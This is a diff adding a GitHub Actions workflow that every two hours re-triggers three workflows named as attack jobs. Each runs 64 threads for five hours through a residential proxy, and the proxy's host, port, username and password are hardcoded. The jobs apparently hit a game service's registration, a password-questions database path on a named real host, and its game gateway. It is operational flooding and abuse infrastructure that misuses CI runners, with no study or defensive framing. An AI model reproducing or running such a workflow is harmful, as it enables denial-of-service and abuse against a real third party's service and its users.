@@ -1,0 +1,46 @@
+name: loop
+
+on:
+  schedule:
+    - cron: "0 */2 * * *"
+  workflow_dispatch:
+
+jobs:
+  kick:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    permissions:
+      actions: write
+      contents: read
+    steps:
+      - name: re-dispatch all attack workflows
+        env:
+          GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+        run: |
+          set -e
+          PX_HOST="as.j781.kdlfps.com"
+          PX_PORT="18866"
+          PX_USER="f1774992059"
+          PX_PASS="6scn3pdz"
+
+          echo "== 注册写库 =="
+          gh workflow run atk-resi-reg.yml \
+            -f hours=5 -f threads=64 \
+            -f px_host=$PX_HOST -f px_port=$PX_PORT -f px_user=$PX_USER -f px_pass=$PX_PASS \
+            -R "${{ github.repository }}"
+
+          sleep 5
+          echo "== 查库 =="
+          gh workflow run atk-resi-db.yml \
+            -f hours=5 -f threads=64 -f path=/rf4/passwd/questions -f host=tiandao.yflnas.cn \
+            -f px_host=$PX_HOST -f px_port=$PX_PORT -f px_user=$PX_USER -f px_pass=$PX_PASS \
+            -R "${{ github.repository }}"
+
+          sleep 5
+          echo "== 游戏网关长连接 =="
+          gh workflow run atk-resi-game.yml \
+            -f hours=5 -f threads=64 -f hold=60 \
+            -f px_host=$PX_HOST -f px_port=$PX_PORT -f px_user=$PX_USER -f px_pass=$PX_PASS \
+            -R "${{ github.repository }}"
+
+          echo "done"
